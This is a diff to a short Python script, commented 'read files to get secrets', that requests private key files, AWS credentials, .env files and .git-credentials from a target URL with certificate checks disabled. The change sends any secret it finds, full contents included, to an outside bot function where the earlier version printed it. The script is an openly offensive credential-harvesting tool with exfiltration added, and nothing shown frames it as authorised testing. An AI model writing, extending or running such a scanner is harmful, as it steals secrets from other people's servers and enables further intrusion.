@@ -2,9 +2,9 @@
 
 #read files to get secrets
 
-
-
 import requests
+
+from  bot import  bot_secret
 
 
 def exposed_dir( url ):
@@ -15,9 +15,8 @@ def exposed_dir( url ):
 '/.ssh/authorized_keys',
 '/.ssh/id_ed25519',
 '/.aws/credentials',
-'/.hermes/.env',
 '/.env',
-
+'/.git-credentials',
 
 ]
 
@@ -27,8 +26,8 @@ def exposed_dir( url ):
 
     r = requests.get(url + lf, verify=False, timeout=5)
     if r.status_code == 200:
-      print(f"SECRET FOUND  {lf} , IN URL -> ::  {url}")
-      print(r.text)
+      msg_info  = f"SECRET FOUND  {lf} , IN URL -> ::  {url}"
+      bot_secret(f'{r.text} {msg_info}')
 
 
 
